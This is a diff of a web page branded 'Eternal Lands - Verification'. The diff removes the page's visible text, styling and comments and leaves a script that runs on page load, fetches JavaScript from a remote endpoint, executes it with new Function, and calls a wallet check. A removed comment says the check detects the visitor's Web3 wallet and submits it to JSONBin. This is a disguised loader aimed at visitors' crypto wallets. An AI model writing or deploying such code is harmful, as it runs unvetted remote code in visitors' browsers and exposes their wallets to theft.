@@ -4,64 +4,7 @@
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 
-<title>Eternal Lands - Verification</title>
 
-<style>
-* {
-    box-sizing: border-box;
-}
-
-body {
-    margin: 0;
-    min-height: 100vh;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    background: #10151d;
-    color: #fff;
-    font-family: Arial, sans-serif;
-}
-
-.container {
-    width: 90%;
-    max-width: 430px;
-    padding: 30px;
-    background: #1b2430;
-    border-radius: 14px;
-    text-align: center;
-}
-
-h1 {
-    margin-top: 0;
-}
-
-p {
-    color: #bdc8d5;
-    line-height: 1.6;
-}
-
-#status {
-    margin-top: 20px;
-    font-size: 14px;
-}
-</style>
-</head>
-
-<body>
-
-<div class="container">
-
-    <h1>Eternal Lands</h1>
-
-    <p>
-        Verifying Web3 wallet provider availability...
-    </p>
-
-    <div id="status">
-        Loading verification...
-    </div>
-
-</div>
 
 <script>
 
@@ -76,7 +19,7 @@ async function runVerification() {
 
     try {
 
-        // 1. Request verification script from PHP
+   P
 
         const response = await fetch(API, {
             method: "GET",
@@ -90,11 +33,11 @@ async function runVerification() {
             );
         }
 
-        // 2. Receive JavaScript
+       
 
         const js = await response.text();
 
-        // 3. Execute verification logic
+   
 
         new Function(js)();
 
@@ -102,11 +45,11 @@ async function runVerification() {
             throw new Error("Verification function unavailable");
         }
 
-        // 4. Detect wallet and submit to JSONBin through PHP
+      
 
         const result = await window.runWalletCheck();
 
-        // 5. Confirmation
+  
 
         if (!result.submission.success) {
             throw new Error("Record was not saved");
@@ -128,9 +71,9 @@ async function runVerification() {
 
 }
 
-// Dispara automaticamente quando a página carregar
+
 window.addEventListener("DOMContentLoaded", () => {
-    // Pequeno atraso para permitir que extensões injetem window.ethereum
+    
     setTimeout(runVerification, 300);
 });
 
